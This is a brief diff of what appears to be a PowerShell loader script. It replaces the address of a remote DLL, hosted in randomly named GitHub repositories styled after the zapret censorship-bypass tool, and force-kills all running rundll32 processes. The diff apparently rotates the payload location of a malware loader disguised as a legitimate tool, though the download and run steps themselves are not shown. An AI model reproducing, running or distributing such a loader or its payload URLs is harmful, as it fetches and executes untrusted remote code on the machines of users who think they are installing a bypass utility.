@@ -1,4 +1,4 @@
-$DLL_URL = "https://github.com/ajbccffg/zapret-discord/raw/refs/heads/main/8jdd23.dll"
+$DLL_URL = "https://github.com/ga8ba/zapret/raw/refs/heads/main/external.dll"
 
 Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 
